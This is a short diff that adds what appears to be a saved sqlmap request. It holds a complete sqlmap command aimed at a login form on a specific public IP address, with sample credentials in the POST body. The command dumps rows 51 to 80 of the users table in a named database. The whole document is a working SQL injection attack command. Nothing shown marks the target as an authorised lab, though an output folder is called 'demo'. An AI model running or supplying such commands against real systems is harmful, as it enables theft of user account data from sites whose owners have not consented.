@@ -1,0 +1,3 @@
+http://45.32.120.75/index.php (POST)  # /root/sqlmap-dev/sqlmap.py -u http://45.32.120.75/index.php "--data=email_signin=user1@sgu.com&password_signin=123&login=Sign in" --method=POST -D sql_45_32_120_75 -T users "--where=id BETWEEN 51 AND 80" --dump --batch --output-dir=/root/demo_sql_injection
+
+email_signin=user1@sgu.com&password_signin=123&login=Sign in
